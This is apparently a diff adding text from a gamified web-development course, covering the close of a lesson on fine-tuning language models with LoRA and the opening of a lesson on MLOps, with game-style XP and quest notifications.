+# Hold out 10-20% for evaluation
+6. Your Quest: Fine-tune a Model
+ BOSS FIGHT
+BOSS FIGHT: Fine-tune a model:
+1. Prepare 100+ examples in JSONL format
+2. Choose base model (GPT-4o-mini, Llama, etc.)
+3. Fine-tune with LoRA or QLoRA
+4. Evaluate on held-out test set
+5. Deploy and monitor performance
+LLM Fine-tuning: Training Your AI AI-Driven Full Stack Web Dev
+Page 4
+ SYSTEM NOTIFICATION
+QUEST COMPLETE: LLM Fine-tuning Mastery
++300 Developer XP
+Skill Unlocked: AI Customization
+Rank: SSS+ → SSS+
+New Title: "Shadow Throne"
+You now command your own AI.
+The next Gate awaits: MLOps.
+LLM Fine-tuning: Training Your AI AI-Driven Full Stack Web Dev
+Page 5
+References & Official Sources
+1. OpenAI Fine-tuning Guide
+https://platform.openai.com/docs/guides/fine-tuning
+2. Hugging Face Fine-tuning
+https://huggingface.co/docs/transformers/training
+3. LoRA Paper
+https://arxiv.org/abs/2106.09685
+MLOps: ML
+in Production
+Arc 7: Shadow Throne — Gate 38 of 46
+Rank: SSS+ → SSS+ · +250 XP · Skill: ML Operations
+The Developer System · Solo Leveling Style · All Content Verified Against Official Docs
+MLOps: ML in Production AI-Driven Full Stack Web Dev
+Page 2
+Table of Contents
+1. The MLOps Battlefield
+2. What is MLOps?
+3. ML Pipeline Components
+4. Model Versioning & Registry
+5. Monitoring ML Models
+6. Your Quest: Build ML Pipeline
+ THE SYSTEM SAYS
+"Training a model is one battle. Deploying it is another. MLOps ensures your models stay accurate,
+reliable, and updated in production." — The Developer System
+1. The MLOps Battlefield
+ SYSTEM NOTIFICATION
+NEW QUEST AVAILABLE
+Quest: Master MLOps
+Reward: +250 Developer XP
+Rank Required: SSS+
+Skill to Unlock: ML Operations
+Proceed? (Y/N)
+2. What is MLOps?
+MLOps combines Machine Learning, DevOps, and Data Engineering to reliably deploy and maintain ML
+systems in production.
